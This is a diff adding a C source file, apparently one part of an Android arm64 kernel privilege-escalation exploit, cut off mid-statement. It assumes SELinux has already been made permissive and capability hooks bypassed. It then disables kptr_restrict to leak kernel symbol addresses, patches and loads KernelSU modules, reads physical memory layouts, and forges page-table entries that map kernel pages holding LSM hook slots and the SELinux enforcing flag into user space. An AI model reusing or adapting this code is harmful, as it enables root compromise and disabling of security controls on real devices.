@@ -1,0 +1,728 @@
+/*
+ * ksu_gate.inc — KernelSU 加载门测试（G1/G2/G3 共用）
+ *
+ * 在调用者已打开权限门（static_call keys 旁路 + selinux permissive）的窗口内：
+ *   1. kptr_restrict: 读原值 -> 写 0 -> 复制 /proc/kallsyms（真实地址）-> 写回 2
+ *   2. 由 kallsyms 生成 syms.txt（link = runtime - slide），核对已知 link 地址
+ *   3. ko_patch_new manager_raw.ko -> manager_patched.ko（PATCHED/MISSING=0，
+ *      vermagic 精确、无 UND 符号）
+ *   4. init_module(lko.ko, "allow_shell=1") -> 预期 -EEXIST（kernelsu 已 Live）
+ *      init_module(manager_patched.ko, "allow_shell=1") -> 预期 -EEXIST
+ *   5. init_module(t769c.ko, "") -> 预期 0（真实 LOADED）-> /proc/modules Live
+ *      delete_module("t769c", O_NONBLOCK) -> 预期 0
+ *   6. 辅助原语核对：/proc/iomem 真实地址、/proc/self/pagemap PFN、
+ *      bpf(BPF_MAP_CREATE)
+ *
+ * 需要调用者已定义 logmsg()。返回失败项计数（0=全部通过）。
+ */
+#include <errno.h>
+#include <fcntl.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/mman.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+#include <unistd.h>
+
+#ifndef __NR_init_module
+#define __NR_init_module 105
+#endif
+#ifndef __NR_delete_module
+#define __NR_delete_module 106
+#endif
+#ifndef __NR_bpf
+#define __NR_bpf 280
+#endif
+
+#define KG_DIR_DEFAULT "/data/local/tmp/ksu_gate"
+#define KG_SLOTS 1024
+#define KG_MAX_SYMS 512
+#define KG_LINK_BPF_CAPABLE 0xffffffc08024d94cULL
+#define KG_LINK_BPF_CAPSET  0xffffffc0806993b0ULL
+/* selinux_state 内核镜像数据 link = 0xffffffc080000000 + (pa_base+0x299a000 对应镜像偏移 0x299a630) */
+#define KG_LINK_SELINUX_ST  0xffffffc08299a630ULL
+
+static inline void kg_dsb_ish(void) { __asm__ __volatile__("dsb ish" ::: "memory"); }
+static int kg_fail;
+static const char *kg_memmem(const char *hay, size_t hlen, const char *needle);
+static void kg_check(int cond, const char *name) {
+    if (cond) logmsg("KSUGATE CHECK PASS %s", name);
+    else { logmsg("KSUGATE CHECK FAIL %s", name); kg_fail++; }
+}
+
+static const char *kg_dir(void) {
+    const char *d = getenv("KSU_GATE_DIR");
+    return (d && *d) ? d : KG_DIR_DEFAULT;
+}
+
+static int kg_read_file(const char *path, char **out, size_t *outlen) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return -errno;
+    size_t cap = 1 << 20, len = 0;
+    char *buf = malloc(cap);
+    if (!buf) { close(fd); return -ENOMEM; }
+    for (;;) {
+        if (len == cap) {
+            if (cap >= (64u << 20)) { free(buf); close(fd); return -EFBIG; }
+            cap <<= 1;
+            char *nb = realloc(buf, cap);
+            if (!nb) { free(buf); close(fd); return -ENOMEM; }
+            buf = nb;
+        }
+        ssize_t n = read(fd, buf + len, cap - len);
+        if (n < 0) { if (errno == EINTR) continue; int e = errno; free(buf); close(fd); return -e; }
+        if (n == 0) break;
+        len += (size_t)n;
+    }
+    close(fd);
+    *out = buf; *outlen = len;
+    return 0;
+}
+
+static int kg_write_str(const char *path, const char *s) {
+    int fd = open(path, O_WRONLY);
+    if (fd < 0) return -errno;
+    ssize_t n = write(fd, s, strlen(s));
+    int e = (n < 0) ? -errno : 0;
+    close(fd);
+    return e;
+}
+
+static int kg_read_int_file(const char *path, long *val) {
+    char *b = NULL; size_t n = 0;
+    int r = kg_read_file(path, &b, &n);
+    if (r < 0) return r;
+    if (n == 0) { free(b); return -EIO; }
+    b[n < 63 ? n : 63] = 0;
+    *val = strtol(b, NULL, 10);
+    free(b);
+    return 0;
+}
+
+static uint64_t kg_hash(const char *s) {
+    uint64_t h = 1469598103934665603ULL;
+    for (; *s; s++) { h ^= (unsigned char)*s; h *= 1099511628211ULL; }
+    return h;
+}
+
+struct kg_und {
+    char name[160];
+    uint64_t addr;
+    int found;
+    int dups;
+};
+
+static int kg_parse_kallsyms_line(const char *p, const char *end, uint64_t *addr,
+                                  char *name, size_t ncap) {
+    /* "hexaddr type name[\t[mod]]" */
+    const char *q = p;
+    uint64_t a = 0; int digits = 0;
+    while (q < end && *q != ' ' && *q != '\t') {
+        int v;
+        if (*q >= '0' && *q <= '9') v = *q - '0';
+        else if (*q >= 'a' && *q <= 'f') v = *q - 'a' + 10;
+        else if (*q >= 'A' && *q <= 'F') v = *q - 'A' + 10;
+        else return -1;
+        a = (a << 4) | (uint64_t)v;
+        digits++; q++;
+    }
+    if (digits == 0 || q >= end) return -1;
+    while (q < end && (*q == ' ' || *q == '\t')) q++;
+    if (q >= end) return -1;
+    q++; /* type char */
+    if (q >= end || (*q != ' ' && *q != '\t')) return -1;
+    while (q < end && (*q == ' ' || *q == '\t')) q++;
+    size_t i = 0;
+    while (q < end && *q != '\n' && *q != ' ' && *q != '\t' && i + 1 < ncap)
+        name[i++] = *q++;
+    name[i] = 0;
+    if (i == 0) return -1;
+    *addr = a;
+    return 0;
+}
+
+/* 返回 1=found&Live, 0=not found, -1=found not Live; line 输出该行 */
+static int kg_module_state(const char *want, char *line, size_t lcap) {
+    char *b = NULL; size_t n = 0;
+    int r = kg_read_file("/proc/modules", &b, &n);
+    if (r < 0) return 0;
+    int found = 0;
+    size_t i = 0;
+    while (i < n) {
+        size_t j = i;
+        while (j < n && b[j] != '\n') j++;
+        size_t len = j - i;
+        size_t wl = strlen(want);
+        if (len > wl && memcmp(b + i, want, wl) == 0 && b[i + wl] == ' ') {
+            found = 1;
+            if (line && lcap) {
+                size_t cp = len < lcap - 1 ? len : lcap - 1;
+                memcpy(line, b + i, cp); line[cp] = 0;
+            }
+            /* state word: find " Live" or " Coming"/" Going" */
+            if (len >= 5 && kg_memmem(b + i, len, " Live")) { free(b); return 1; }
+            free(b); return -1;
+        }
+        i = j + 1;
+    }
+    free(b);
+    return found ? -1 : 0;
+}
+
+static long kg_init_file(const char *path, const char *args, int *err_out) {
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) { *err_out = errno; return -2; }
+    struct stat st;
+    if (fstat(fd, &st) != 0) { int e = errno; close(fd); *err_out = e; return -3; }
+    void *buf = mmap(NULL, (size_t)st.st_size, PROT_READ, MAP_PRIVATE, fd, 0);
+    close(fd);
+    if (buf == MAP_FAILED) { *err_out = errno; return -4; }
+    errno = 0;
+    long rc = syscall(__NR_init_module, buf, (unsigned long)st.st_size, args);
+    int e = errno;
+    munmap(buf, (size_t)st.st_size);
+    *err_out = e;
+    return rc;
+}
+
+static int kg_count_und(const unsigned char *d, size_t len) {
+    if (len < 64 || memcmp(d, "\x7f""ELF", 4) != 0) return -1;
+    uint64_t shoff; uint16_t shentsize, shnum;
+    memcpy(&shoff, d + 0x28, 8);
+    memcpy(&shentsize, d + 0x3a, 2);
+    memcpy(&shnum, d + 0x3c, 2);
+    if (shentsize != 64 || shoff + (uint64_t)shnum * 64 > len) return -1;
+    const unsigned char *sym = NULL, *str = NULL;
+    size_t symsz = 0, strsz = 0;
+    for (int i = 1; i < shnum; i++) {
+        const unsigned char *s = d + shoff + (size_t)i * 64;
+        uint32_t type, link; uint64_t off, sz;
+        memcpy(&type, s + 4, 4);
+        memcpy(&off, s + 0x18, 8);
+        memcpy(&sz, s + 0x20, 8);
+        memcpy(&link, s + 0x28, 4);
+        if (type == 2 && link < shnum) {
+            sym = d + off; symsz = (size_t)sz;
+            const unsigned char *ls = d + shoff + (size_t)link * 64;
+            uint64_t loff, lsz;
+            memcpy(&loff, ls + 0x18, 8);
+            memcpy(&lsz, ls + 0x20, 8);
+            str = d + loff; strsz = (size_t)lsz;
+        }
+    }
+    if (!sym || !str) return -1;
+    int und = 0;
+    for (size_t o = 0; o + 24 <= symsz; o += 24) {
+        uint32_t nameoff; uint16_t shndx;
+        memcpy(&nameoff, sym + o, 4);
+        memcpy(&shndx, sym + o + 6, 2);
+        if (shndx == 0 && nameoff != 0 && nameoff < strsz) {
+            const char *nm = (const char *)(str + nameoff);
+            if (nm[0]) und++;
+        }
+    }
+    return und;
+}
+
+static const char *kg_memmem(const char *hay, size_t hlen, const char *needle) {
+    size_t nlen = strlen(needle);
+    if (nlen == 0 || hlen < nlen) return NULL;
+    for (size_t i = 0; i + nlen <= hlen; i++)
+        if (memcmp(hay + i, needle, nlen) == 0) return hay + i;
+    return NULL;
+}
+
+static int ksu_gate_tests(uint64_t slide, const char *tag) {
+    kg_fail = 0;
+    char dir[256];
+    snprintf(dir, sizeof(dir), "%s", kg_dir());
+    char p_kallsyms[320], p_syms[320], p_log[320], p_raw[320], p_out[320];
+    char p_lko[320], p_t769c[320], p_unds[320], p_patch[320];
+    snprintf(p_kallsyms, sizeof(p_kallsyms), "%s/kallsyms.txt", dir);
+    snprintf(p_syms, sizeof(p_syms), "%s/syms.txt", dir);
+    snprintf(p_log, sizeof(p_log), "%s/ko_patch.log", dir);
+    snprintf(p_raw, sizeof(p_raw), "%s/manager_raw.ko", dir);
+    snprintf(p_out, sizeof(p_out), "%s/manager_patched.ko", dir);
+    snprintf(p_lko, sizeof(p_lko), "%s/lko.ko", dir);
+    snprintf(p_t769c, sizeof(p_t769c), "%s/t769c.ko", dir);
+    snprintf(p_unds, sizeof(p_unds), "%s/manager_undsyms.txt", dir);
+    snprintf(p_patch, sizeof(p_patch), "%s/ko_patch_new", dir);
+
+    long enforce = -1;
+    kg_read_int_file("/sys/fs/selinux/enforce", &enforce);
+    logmsg("KSUGATE[%s] start uid=%d euid=%d enforce=%ld slide=0x%llx dir=%s",
+           tag ? tag : "?", (int)getuid(), (int)geteuid(), enforce,
+           (unsigned long long)slide, dir);
+    kg_check(enforce == 0, "gate_enforcing_0");
+
+    /* ---- 1. kptr_restrict -> kallsyms ---- */
+    long kptr_orig = -1;
+    int r = kg_read_int_file("/proc/sys/kernel/kptr_restrict", &kptr_orig);
+    logmsg("KSUGATE kptr_restrict read rc=%d val=%ld", r, kptr_orig);
+    int wr0 = kg_write_str("/proc/sys/kernel/kptr_restrict", "0\n");
+    long kptr_now = -1;
+    kg_read_int_file("/proc/sys/kernel/kptr_restrict", &kptr_now);
+    logmsg("KSUGATE kptr_restrict write 0 rc=%d readback=%ld", wr0, kptr_now);
+    kg_check(wr0 == 0 && kptr_now == 0, "kptr_write_0");
+
+    char *ks = NULL; size_t kslen = 0;
+    int kr = kg_read_file("/proc/kallsyms", &ks, &kslen);
+    logmsg("KSUGATE kallsyms read rc=%d len=%zu", kr, kslen);
+    kg_check(kr == 0 && kslen > 100000, "kallsyms_read");
+    if (kr == 0) {
+        int wfd = open(p_kallsyms, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        ssize_t wn = wfd >= 0 ? write(wfd, ks, kslen) : -1;
+        if (wfd >= 0) close(wfd);
+        logmsg("KSUGATE kallsyms copy fd=%d write=%zd errno=%d", wfd, wn, errno);
+    }
+    /* restore kptr_restrict immediately */
+    int wr2 = kg_write_str("/proc/sys/kernel/kptr_restrict", "2\n");
+    long kptr_rb = -1;
+    kg_read_int_file("/proc/sys/kernel/kptr_restrict", &kptr_rb);
+    logmsg("KSUGATE kptr_restrict restore 2 rc=%d readback=%ld", wr2, kptr_rb);
+    kg_check(wr2 == 0 && kptr_rb == 2, "kptr_restore_2");
+    /* verify kallsyms hides addresses again */
+    {
+        char *k2 = NULL; size_t n2 = 0;
+        int r2 = kg_read_file("/proc/kallsyms", &k2, &n2);
+        int hidden = 0;
+        if (r2 == 0 && n2 > 0) {
+            size_t lim = n2 < 4096 ? n2 : 4096;
+            hidden = 1;
+            for (size_t i = 0; i < lim; i++) {
+                if (k2[i] == '\n') {
+                    /* check first line address is zero */
+                    uint64_t a; char nm[128];
+                    if (kg_parse_kallsyms_line(k2, k2 + i, &a, nm, sizeof(nm)) == 0 && a != 0)
+                        hidden = 0;
+                    break;
+                }
+            }
+        }
+        logmsg("KSUGATE kallsyms after restore: read rc=%d hidden=%d", r2, hidden);
+        kg_check(r2 == 0 && hidden, "kallsyms_hidden_after_restore");
+        free(k2);
+    }
+
+    /* ---- 2. parse kallsyms -> syms.txt ---- */
+    if (kr == 0) {
+        char *ul = NULL; size_t ulen = 0;
+        int ur = kg_read_file(p_unds, &ul, &ulen);
+        struct kg_und *unds = calloc(KG_MAX_SYMS, sizeof(*unds));
+        int nund = 0;
+        if (ur == 0 && unds) {
+            size_t i = 0;
+            while (i < ulen && nund < KG_MAX_SYMS) {
+                size_t j = i;
+                while (j < ulen && ul[j] != '\n' && ul[j] != '\r') j++;
+                size_t l = j - i;
+                if (l > 0 && l < sizeof(unds[0].name)) {
+                    memcpy(unds[nund].name, ul + i, l);
+                    unds[nund].name[l] = 0;
+                    nund++;
+                }
+                i = j + 1;
+            }
+        }
+        free(ul);
+        int *ht = malloc(sizeof(int) * KG_SLOTS);
+        if (ht) for (int i = 0; i < KG_SLOTS; i++) ht[i] = -1;
+        for (int i = 0; ht && i < nund; i++) {
+            uint64_t h = kg_hash(unds[i].name) & (KG_SLOTS - 1);
+            while (ht[h] != -1) h = (h + 1) & (KG_SLOTS - 1);
+            ht[h] = i;
+        }
+        long lines = 0, nonzero = 0, dup_und = 0;
+        uint64_t a_capable = 0, a_capset = 0, a_selinux = 0;
+        size_t pos = 0;
+        while (pos < kslen) {
+            size_t e = pos;
+            while (e < kslen && ks[e] != '\n') e++;
+            uint64_t a; char nm[160];
+            if (kg_parse_kallsyms_line(ks + pos, ks + e, &a, nm, sizeof(nm)) == 0) {
+                lines++;
+                if (a) {
+                    nonzero++;
+                    if (!a_capable && strcmp(nm, "bpf_lsm_capable") == 0) a_capable = a;
+                    if (!a_capset && strcmp(nm, "bpf_lsm_capset") == 0) a_capset = a;
+                    if (!a_selinux && strcmp(nm, "selinux_state") == 0) a_selinux = a;
+                    if (ht) {
+                        uint64_t h = kg_hash(nm) & (KG_SLOTS - 1);
+                        while (ht[h] != -1) {
+                            struct kg_und *u = &unds[ht[h]];
+                            if (strcmp(u->name, nm) == 0) {
+                                if (!u->found) { u->addr = a; u->found = 1; }
+                                else u->dups++;
+                                break;
+                            }
+                            h = (h + 1) & (KG_SLOTS - 1);
+                        }
+                    }
+                }
+            }
+            pos = e + 1;
+        }
+        int found = 0, missing = 0;
+        for (int i = 0; i < nund; i++) {
+            if (unds[i].found) { found++; if (unds[i].dups) dup_und += unds[i].dups; }
+            else { missing++; if (missing <= 8) logmsg("KSUGATE und missing: %s", unds[i].name); }
+        }
+        logmsg("KSUGATE kallsyms lines=%ld nonzero=%ld und=%d found=%d missing=%d dups=%ld",
+               lines, nonzero, nund, found, missing, dup_und);
+        kg_check(nonzero > 100000 && nund > 0 && missing == 0, "kallsyms_parse_syms");
+
+        if (a_capable) {
+            uint64_t link = a_capable - slide;
+            logmsg("KSUGATE xcheck bpf_lsm_capable runtime=0x%llx link=0x%llx expect=0x%llx %s",
+                   (unsigned long long)a_capable, (unsigned long long)link,
+                   (unsigned long long)KG_LINK_BPF_CAPABLE,
+                   link == KG_LINK_BPF_CAPABLE ? "OK" : "MISMATCH");
+            kg_check(link == KG_LINK_BPF_CAPABLE, "xcheck_bpf_lsm_capable");
+        } else {
+            logmsg("KSUGATE xcheck bpf_lsm_capable NOT FOUND in kallsyms");
+        }
+        if (a_capset) {
+            uint64_t link = a_capset - slide;
+            logmsg("KSUGATE xcheck bpf_lsm_capset runtime=0x%llx link=0x%llx expect=0x%llx %s",
+                   (unsigned long long)a_capset, (unsigned long long)link,
+                   (unsigned long long)KG_LINK_BPF_CAPSET,
+                   link == KG_LINK_BPF_CAPSET ? "OK" : "MISMATCH");
+            kg_check(link == KG_LINK_BPF_CAPSET, "xcheck_bpf_lsm_capset");
+        }
+        if (a_selinux) {
+            uint64_t link = a_selinux - slide;
+            logmsg("KSUGATE xcheck selinux_state runtime=0x%llx link=0x%llx expect=0x%llx %s",
+                   (unsigned long long)a_selinux, (unsigned long long)link,
+                   (unsigned long long)KG_LINK_SELINUX_ST,
+                   link == KG_LINK_SELINUX_ST ? "OK" : "MISMATCH");
+            kg_check(link == KG_LINK_SELINUX_ST, "xcheck_selinux_state");
+        }
+
+        FILE *sf = fopen(p_syms, "w");
+        int written = 0, badrange = 0;
+        if (sf) {
+            for (int i = 0; i < nund; i++) {
+                if (!unds[i].found) continue;
+                uint64_t link = unds[i].addr - slide;
+                if (unds[i].addr <= slide || link < 0xffffff8000000000ULL ||
+                    link >= 0xffffffd000000000ULL) {
+                    badrange++;
+                    if (badrange <= 4)
+                        logmsg("KSUGATE sym badrange %s runtime=0x%llx link=0x%llx",
+                               unds[i].name, (unsigned long long)unds[i].addr,
+                               (unsigned long long)link);
+                    continue;
+                }
+                fprintf(sf, "%s 0x%llx\n", unds[i].name, (unsigned long long)link);
+                written++;
+            }
+            fclose(sf);
+        }
+        logmsg("KSUGATE syms.txt written=%d badrange=%d path=%s", written, badrange, p_syms);
+        kg_check(sf != NULL && written == nund && badrange == 0 && nund > 0, "syms_written");
+        free(ht);
+        free(unds);
+    }
+    free(ks);
+
+    /* ---- 3. ko_patch manager_raw.ko ---- */
+    char rel[128] = {0};
+    {
+        char *rb = NULL; size_t rn = 0;
+        if (kg_read_file("/proc/sys/kernel/osrelease", &rb, &rn) == 0) {
+            size_t l = 0;
+            while (l < rn && l + 1 < sizeof(rel) && rb[l] != '\n') { rel[l] = rb[l]; l++; }
+            rel[l] = 0;
+            free(rb);
+        }
+        logmsg("KSUGATE osrelease=%s", rel);
+    }
+    char slide_str[32];
+    snprintf(slide_str, sizeof(slide_str), "0x%llx", (unsigned long long)slide);
+    {
+        pid_t pid = fork();
+        if (pid == 0) {
+            int lf = open(p_log, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+            if (lf >= 0) { dup2(lf, 1); dup2(lf, 2); close(lf); }
+            execl(p_patch, "ko_patch_new", p_raw, p_out, p_syms, slide_str, rel, (char *)NULL);
+            _exit(127);
+        }
+        int st = 0;
+        if (pid > 0) waitpid(pid, &st, 0);
+        int ex = WIFEXITED(st) ? WEXITSTATUS(st) : -1;
+        char *lg = NULL; size_t ln = 0;
+        int lr = kg_read_file(p_log, &lg, &ln);
+        int patched = -1, missing = -1;
+        if (lr == 0 && lg) {
+            const char *pp = kg_memmem(lg, ln, "PATCHED=");
+            if (pp) sscanf(pp, "PATCHED=%d MISSING=%d", &patched, &missing);
+            const char *mm = kg_memmem(lg, ln, "MISSING_SYM=");
+            if (mm) {
+                size_t l = 0;
+                while (mm + l < lg + ln && mm[l] != '\n' && l < 120) l++;
+                logmsg("KSUGATE ko_patch first missing: %.*s", (int)l, mm);
+            }
+        }
+        logmsg("KSUGATE ko_patch exit=%d PATCHED=%d MISSING=%d loglen=%zu",
+               ex, patched, missing, ln);
+        free(lg);
+        kg_check(ex == 0 && patched > 0 && missing == 0, "ko_patch_ok");
+    }
+    {
+        char *ob = NULL; size_t on = 0;
+        int orr = kg_read_file(p_out, &ob, &on);
+        int und = (orr == 0) ? kg_count_und((const unsigned char *)ob, on) : -1;
+        char vexp[320];
+        snprintf(vexp, sizeof(vexp), "vermagic=%s SMP preempt mod_unload modversions aarch64", rel);
+        int hasver = (orr == 0 && ob) ? (kg_memmem(ob, on, vexp) != NULL) : 0;
+        logmsg("KSUGATE patched.ko read=%d size=%zu und=%d vermagic_exact=%d",
+               orr, on, und, hasver);
+        kg_check(orr == 0 && on > 100000 && und == 0 && hasver, "patched_ko_valid");
+        free(ob);
+    }
+
+    /* ---- 4. init_module(lko.ko) & init_module(manager_patched.ko) ---- */
+    {
+        int e1 = 0;
+        long rc1 = kg_init_file(p_lko, "allow_shell=1", &e1);
+        char ml[256] = {0};
+        int st1 = kg_module_state("kernelsu", ml, sizeof(ml));
+        logmsg("KSUGATE init_module(lko) rc=%ld errno=%d (%s) kernelsu_live=%d [%s]",
+               rc1, e1, strerror(e1), st1 == 1, ml);
+        kg_check((rc1 == -1 && e1 == EEXIST) || rc1 == 0, "init_lko_gate");
+        kg_check(st1 == 1, "kernelsu_live");
+
+        int e2 = 0;
+        long rc2 = kg_init_file(p_out, "allow_shell=1", &e2);
+        char ml2[256] = {0};
+        int st2 = kg_module_state("kernelsu", ml2, sizeof(ml2));
+        logmsg("KSUGATE init_module(manager_patched) rc=%ld errno=%d (%s) kernelsu_live=%d",
+               rc2, e2, strerror(e2), st2 == 1);
+        kg_check((rc2 == -1 && e2 == EEXIST) || rc2 == 0, "init_manager_patched_gate");
+        kg_check(st2 == 1, "kernelsu_live_after");
+    }
+
+    /* ---- 5. init_module(t769c.ko) -> LOADED -> delete_module ---- */
+    {
+        int e3 = 0;
+        long rc3 = kg_init_file(p_t769c, "", &e3);
+        logmsg("KSUGATE init_module(t769c) rc=%ld errno=%d (%s)", rc3, e3, strerror(e3));
+        kg_check(rc3 == 0, "init_t769c_loaded");
+        char ml[256] = {0};
+        int st = kg_module_state("t769c", ml, sizeof(ml));
+        struct stat sst;
+        int sysfs = (stat("/sys/module/t769c", &sst) == 0);
+        logmsg("KSUGATE t769c state=%d sysfs=%d [%s]", st, sysfs, ml);
+        kg_check(st == 1 && sysfs, "t769c_live");
+        errno = 0;
+        long drc = syscall(__NR_delete_module, "t769c", O_NONBLOCK);
+        int de = errno;
+        char ml2[256] = {0};
+        int st2 = kg_module_state("t769c", ml2, sizeof(ml2));
+        logmsg("KSUGATE delete_module(t769c) rc=%ld errno=%d (%s) state_after=%d",
+               drc, de, strerror(de), st2);
+        kg_check(drc == 0 && st2 == 0, "t769c_deleted");
+    }
+
+    /* ---- 6. auxiliary primitives under the gate ---- */
+    {
+        char *ib = NULL; size_t in = 0;
+        int ir = kg_read_file("/proc/iomem", &ib, &in);
+        int kcode = 0;
+        if (ir == 0 && ib) {
+            const char *p = kg_memmem(ib, in, "Kernel code");
+            if (p) {
+                /* find start of line */
+                const char *ls = p;
+                while (ls > ib && ls[-1] != '\n') ls--;
+                size_t l = 0;
+                while (p + l < ib + in && p[l] != '\n' && l < 100) l++;
+                logmsg("KSUGATE iomem Kernel code: %.*s", (int)(p + l - ls), ls);
+                unsigned long long a = strtoull(ls, NULL, 16);
+                kcode = (a != 0);
+            }
+        }
+        logmsg("KSUGATE iomem read rc=%d len=%zu kcode_nonzero=%d", ir, in, kcode);
+        kg_check(ir == 0 && kcode, "iomem_real_addrs");
+        free(ib);
+    }
+    {
+        void *p = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+        int ok = 0;
+        if (p != MAP_FAILED) {
+            *(volatile char *)p = 0x5a;
+            int fd = open("/proc/self/pagemap", O_RDONLY);
+            if (fd >= 0) {
+                uint64_t ent = 0;
+                off_t off = (off_t)(((uintptr_t)p >> 12) * 8);
+                ssize_t n = pread(fd, &ent, 8, off);
+                close(fd);
+                uint64_t pfn = ent & ((1ULL << 55) - 1);
+                int present = (ent >> 63) & 1;
+                logmsg("KSUGATE pagemap va=%p present=%d pfn=0x%llx struct_page=0x%llx",
+                       p, present, (unsigned long long)pfn,
+                       (unsigned long long)(0xfffffffec0000000ULL + pfn * 64));
+                ok = (n == 8 && present && pfn != 0);
+            } else {
+                logmsg("KSUGATE pagemap open errno=%d", errno);
+            }
+            munmap(p, 4096);
+        }
+        kg_check(ok, "pagemap_pfn");
+    }
+    {
+        struct { uint32_t map_type, key_size, value_size, max_entries, map_flags; uint32_t pad[8]; } attr;
+        memset(&attr, 0, sizeof(attr));
+        attr.map_type = 2; /* BPF_MAP_TYPE_ARRAY */
+        attr.key_size = 4;
+        attr.value_size = 8;
+        attr.max_entries = 1;
+        errno = 0;
+        long fd = syscall(__NR_bpf, 0 /* BPF_MAP_CREATE */, &attr, sizeof(attr));
+        int e = errno;
+        logmsg("KSUGATE bpf(BPF_MAP_CREATE ARRAY) fd=%ld errno=%d (%s)", fd, e, strerror(e));
+        kg_check(fd >= 0, "bpf_map_create");
+        if (fd >= 0) close((int)fd);
+    }
+
+    logmsg("KSUGATE[%s] done fail=%d", tag ? tag : "?", kg_fail);
+    return kg_fail;
+}
+
+/* ---- 自映射路线（L2/L3）共用：用自映射把 PA_K/PA_S 映射到未使用 PTE 槽，
+ * 校验槽位后开 G1 门，执行 ksu_gate_tests，再恢复 keys/enforcing。
+ * pte 为 PTE 页自映射视图；k_idx/s_idx 必须是此前未访问过的 PTE 下标
+ * （避免陈旧 TLB）。返回失败计数（0=全部通过）。 */
+#ifndef KG_OFF_PA_K
+#define KG_OFF_PA_K 0x2991000ULL
+#endif
+#ifndef KG_OFF_PA_S
+#define KG_OFF_PA_S 0x299a000ULL
+#endif
+#ifndef KG_SLOT_CAPSET_0
+#define KG_SLOT_CAPSET_0 0x888
+#define KG_SLOT_CAPSET_1 0x8a0
+#define KG_SLOT_CAPSET_2 0x8b8
+#define KG_SLOT_CAPABLE_0 0x900
+#define KG_SLOT_CAPABLE_1 0x918
+#define KG_SLOT_CAPABLE_2 0x930
+#define KG_SLOT_CAPABLE_3 0x948
+#define KG_OFF_ENFORCING 0x630
+#endif
+#define KG_LK_CAP_CAPABLE       0xffffffc080227b6cULL
+#define KG_LK_SAFESETID_CAPABLE 0xffffffc08024e554ULL
+#define KG_LK_SELINUX_CAPABLE   0xffffffc0800b4964ULL
+#define KG_LK_BPF_LSM_CAPABLE   0xffffffc08024d94cULL
+#define KG_LK_CAP_CAPSET        0xffffffc08031c5e4ULL
+#define KG_LK_SELINUX_CAPSET    0xffffffc080934150ULL
+#define KG_LK_BPF_LSM_CAPSET    0xffffffc0806993b0ULL
+
+static int ksu_gate_selfmap_run(volatile uint64_t *pte, uint8_t *region,
+                                int k_idx, int s_idx, uint64_t pa_base,
+                                uint64_t slide, uint64_t pte_flags, const char *tag) {
+    int fails = 0;
+    logmsg("KSUGATE[%s] selfmap escalate: PTE[%d]=PA_K(0x%llx) PTE[%d]=PA_S(0x%llx)",
+           tag ? tag : "?", k_idx, (unsigned long long)(pa_base + KG_OFF_PA_K),
+           s_idx, (unsigned long long)(pa_base + KG_OFF_PA_S));
+    pte[k_idx] = (pa_base + KG_OFF_PA_K) | pte_flags;
+    pte[s_idx] = (pa_base + KG_OFF_PA_S) | pte_flags;
+    kg_dsb_ish();
+    logmsg("KSUGATE[%s] pte readback k[%d]=0x%llx s[%d]=0x%llx",
+           tag ? tag : "?", k_idx, (unsigned long long)pte[k_idx],
+           s_idx, (unsigned long long)pte[s_idx]);
+    /* 严禁对伪造 PTE 做 mprotect：arm64 私有可写映射的 protection_map 是
+     * PAGE_READONLY，mprotect(PROT_READ|WRITE) 后 PTE 仍是只读；随后首次写入
+     * 会触发 do_wp_page->wp_page_copy，对内核页 put_page（Bad page state）、
+     * 给 VMA 创建 anon_vma（fork 随之复制伪造 PTE），并让后续写落到 COW 副本。
+     * 伪造 PTE 必须保持可写（PTE_DBM 置位、RDONLY 清零，AttrIndx=0 Normal WB），
+     * 使写入不触发缺页、VMA 保持 anon_vma==NULL（fork 跳过该 VMA）。 */
+    volatile uint8_t *k = region + (size_t)k_idx * 0x1000;
+    volatile uint8_t *s = region + (size_t)s_idx * 0x1000;
+    uint64_t exp_c0 = KG_LK_CAP_CAPABLE + slide, exp_c1 = KG_LK_SAFESETID_CAPABLE + slide;
+    uint64_t exp_c2 = KG_LK_SELINUX_CAPABLE + slide, exp_c3 = KG_LK_BPF_LSM_CAPABLE + slide;
+    uint64_t exp_s0 = KG_LK_CAP_CAPSET + slide, exp_s1 = KG_LK_SELINUX_CAPSET + slide;
+    uint64_t exp_s2 = KG_LK_BPF_LSM_CAPSET + slide;
+    uint64_t o_c0 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0);
+    uint64_t o_c1 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_1);
+    uint64_t o_c2 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_2);
+    uint64_t o_c3 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_3);
+    uint64_t o_s0 = *(volatile uint64_t *)(k + KG_SLOT_CAPSET_0);
+    uint64_t o_s1 = *(volatile uint64_t *)(k + KG_SLOT_CAPSET_1);
+    uint64_t o_s2 = *(volatile uint64_t *)(k + KG_SLOT_CAPSET_2);
+    uint32_t a_c0 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_0 + 8);
+    uint32_t a_c1 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_1 + 8);
+    uint32_t a_c2 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_2 + 8);
+    uint32_t a_c3 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_3 + 8);
+    uint32_t a_s0 = *(volatile uint32_t *)(k + KG_SLOT_CAPSET_0 + 8);
+    uint32_t a_s1 = *(volatile uint32_t *)(k + KG_SLOT_CAPSET_1 + 8);
+    uint32_t a_s2 = *(volatile uint32_t *)(k + KG_SLOT_CAPSET_2 + 8);
+    uint8_t enf = *(volatile uint8_t *)(s + KG_OFF_ENFORCING);
+    logmsg("KSUGATE[%s] slots c0=0x%llx c1=0x%llx c2=0x%llx c3=0x%llx s0=0x%llx s1=0x%llx s2=0x%llx enf=%u",
+           tag ? tag : "?", (unsigned long long)o_c0, (unsigned long long)o_c1,
+           (unsigned long long)o_c2, (unsigned long long)o_c3, (unsigned long long)o_s0,
+           (unsigned long long)o_s1, (unsigned long long)o_s2, enf);
+    int slots_ok = (o_c0 == exp_c0 && o_c1 == exp_c1 && o_c2 == exp_c2 && o_c3 == exp_c3 &&
+                    o_s0 == exp_s0 && o_s1 == exp_s1 && o_s2 == exp_s2 &&
+                    a_c0 == 1 && a_c1 == 1 && a_c2 == 1 && a_c3 == 1 &&
